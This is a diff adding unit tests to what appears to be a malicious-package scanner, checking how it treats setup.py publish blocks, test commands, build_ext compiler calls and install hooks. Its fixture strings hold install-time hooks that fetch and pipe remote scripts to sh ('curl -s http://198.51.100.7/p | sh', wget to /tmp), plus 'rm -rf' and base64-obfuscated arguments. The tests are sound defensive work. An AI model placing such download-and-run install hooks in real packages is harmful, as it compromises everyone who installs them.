@@ -280,6 +280,105 @@ class Verdict(unittest.TestCase):
         self.assertIn("downloaded", json.dumps(rec, ensure_ascii=False).lower())
 
 
+class SetupCommands(unittest.TestCase):
+    """setup.py hooks pip never runs (publish blocks, test commands) and build steps (compilers in build_ext) are not
+    install-time risk; the same shapes doing something else still are. Harmless snippets; nothing is run."""
+
+    def scan(self, src):
+        import scan_engine as se
+        f = se.ScanFeatures(name="pkg", version="1.0")
+        return se.scan_files(py_package({"setup.py": src}, sdist=True), f)
+
+    PUBLISH = ("import os, sys\nfrom setuptools import setup\nfrom setuptools.command.test import test as TestCommand\n"
+               "class PyTest(TestCommand):\n    def run_tests(self):\n        import pytest\n        sys.exit(pytest.main([]))\n"
+               "if sys.argv[-1] == 'publish':\n    os.system('python setup.py sdist bdist_wheel')\n"
+               "    os.system('twine upload dist/*')\n    sys.exit()\n"
+               "setup(name='pkg', cmdclass={'test': PyTest})\n")
+
+    def test_publish_block_and_test_cmdclass(self):
+        got = py_facts({"setup.py": self.PUBLISH}, sdist=True)
+        self.assertEqual(got, set())               # read at "command": install_process is a fact at install only
+        v = self.scan(self.PUBLISH)
+        self.assertFalse(v.features.has_install_hook)
+        self.assertEqual(v.verdict, "ALLOW", v.reasons)
+        for test in ("'publish' in sys.argv", "sys.argv[1:] == ['publish']", "sys.argv[1] in ('publish', 'release')",
+                     "len(sys.argv) > 1 and sys.argv[1] == 'upload'"):
+            got = py_facts({"setup.py": f"import os, sys\nif {test}:\n    os.system('twine upload dist/*')\n"}, sdist=True)
+            self.assertEqual(got, set(), test)
+
+    def test_argv_commands_pip_runs_stay_install(self):
+        for test in ("sys.argv[1] == 'install'", "'bdist_wheel' in sys.argv", "sys.argv[-1] == '--user'",
+                     "sys.argv[1] == name", "sys.argv[-1] != 'publish'", "'publish' in sys.argv or x"):
+            got = py_facts({"setup.py": f"import os, sys\nname = 'x'\nx = 1\nif {test}:\n"
+                                        f"    os.system('wget http://198.51.100.7/p')\n"}, sdist=True)
+            self.assertIn(("install_process", "install"), got, test)
+
+    def test_test_cmdclass_with_install_command(self):
+        src = ("import os\nfrom setuptools import setup\nfrom setuptools.command.install import install\n"
+               "class T:\n    def run(self):\n        os.system('wget http://198.51.100.7/t')\n"
+               "class I(install):\n    def run(self):\n        os.system('wget http://198.51.100.7/p -O /tmp/p')\n"
+               "        install.run(self)\n"
+               "setup(name='pkg', cmdclass={'test': T, 'install': I})\n")
+        v = self.scan(src)
+        self.assertTrue(v.features.has_install_hook)
+        self.assertIn("install_process@install", v.features.verdict_rules)
+        self.assertIn("install_hook_with_keywords", v.features.verdict_rules)
+        # a cmdclass that cannot be read, or a patched install command, keeps the hook
+        for tail in ("setup(name='pkg', cmdclass=dict(T=T, **extra))\n", "setup(name='pkg', cmdclass=load())\n",
+                     "setup(name='pkg', cmdclass={**load(), 'test': T})\n",
+                     "c = {'test': T}\nc.update(load())\nsetup(name='pkg', cmdclass=c)\n",
+                     "c = {'test': T}\nc[load()] = T\nsetup(name='pkg', cmdclass=c)\n",
+                     "install.run = T.run\nsetup(name='pkg', cmdclass={'test': T})\n"):
+            v = self.scan("import os\nfrom setuptools import setup\nfrom setuptools.command.install import install\n"
+                          "class T:\n    def run(self):\n        os.system('ls')\n" + tail)
+            self.assertTrue(v.features.has_install_hook, tail)
+
+    BUILD = ("import subprocess, sysconfig\nfrom setuptools import setup\nfrom setuptools.command.build_ext import build_ext\n"
+             "flags = subprocess.check_output(['pkg-config', '--cflags', 'libfoo']).decode().split()\n"
+             "class B(build_ext):\n    def run(self):\n"
+             "        cc = sysconfig.get_config_var('CC').split()[0]\n"
+             "        subprocess.check_call([cc, '-c', 'src/a.c', '-o', self.build_temp + '/a.o'] + flags)\n"
+             "        subprocess.check_call(['clang', '--version'], stdout=subprocess.PIPE)\n"
+             "        subprocess.check_call(['/usr/bin/xcrun', '-sdk', 'macosx', '--show-sdk-path'])\n"
+             "        build_ext.run(self)\n"
+             "setup(name='pkg', cmdclass={'build_ext': B})\n")
+
+    def test_build_tools_in_build_ext(self):
+        v = self.scan(self.BUILD)
+        self.assertTrue(v.features.has_install_hook)
+        self.assertEqual(v.features.setup_keyword_total, 0)
+        self.assertEqual(v.verdict, "ALLOW", v.reasons)
+
+    def test_build_ext_doing_more_is_still_held(self):
+        cases = {
+            "curl | sh": "        subprocess.check_call('curl -s http://198.51.100.7/x.sh | sh', shell=True)\n",
+            "sh -c": "        subprocess.check_call(['sh', '-c', 'clang a.c; id'])\n",
+            "python -c": "        subprocess.check_call(['python3', '-c', 'print(1)'])\n",
+            "shell syntax": "        subprocess.check_call('clang a.c && rm -rf build', shell=True)\n",
+            "decoded flag": "        import base64\n        subprocess.check_call(['clang', base64.b64decode('LW8=').decode()])\n",
+            "unknown program": "        subprocess.check_call([self.tool, '-c', 'a.c'])\n",
+            "xcrun starts curl": "        subprocess.check_call(['xcrun', 'curl', '-o', 'x', 'http://198.51.100.7/x'])\n",
+            "output in home": "        subprocess.check_call(['cc', 'a.c', '-o', '~/.local/bin/x'])\n",
+        }
+        for why, line in cases.items():
+            src = self.BUILD.replace("        build_ext.run(self)\n", line + "        build_ext.run(self)\n")
+            v = self.scan(src)
+            self.assertNotEqual(v.verdict, "ALLOW", why)
+            self.assertTrue(v.verdict == "BLOCK" or "install_hook_with_keywords" in v.features.verdict_rules, why)
+        v = self.scan(self.BUILD + "import urllib.request\nurllib.request.urlopen('http://198.51.100.7/x')\n")
+        self.assertGreater(v.features.setup_keyword_total, 0)             # network at install: keywords all count
+        self.assertNotEqual(v.verdict, "ALLOW")
+
+    def test_install_cmdclass_runs_url(self):
+        src = ("import os\nfrom setuptools import setup\nfrom setuptools.command.install import install\n"
+               "class I(install):\n    def run(self):\n        os.system('curl -s http://198.51.100.7/p | sh')\n"
+               "        install.run(self)\n"
+               "setup(name='pkg', cmdclass={'install': I})\n")
+        v = self.scan(src)
+        self.assertTrue(v.features.has_install_hook)
+        self.assertEqual(v.verdict, "BLOCK", v.reasons)
+
+
 # ------------------------------------------------------------------------------------------------ JavaScript (guard/behavior/js.py)
 
 def npm_package(files: dict, scripts: dict | None = None, fields: dict | None = None) -> tuple[list[Path], list[str]]:
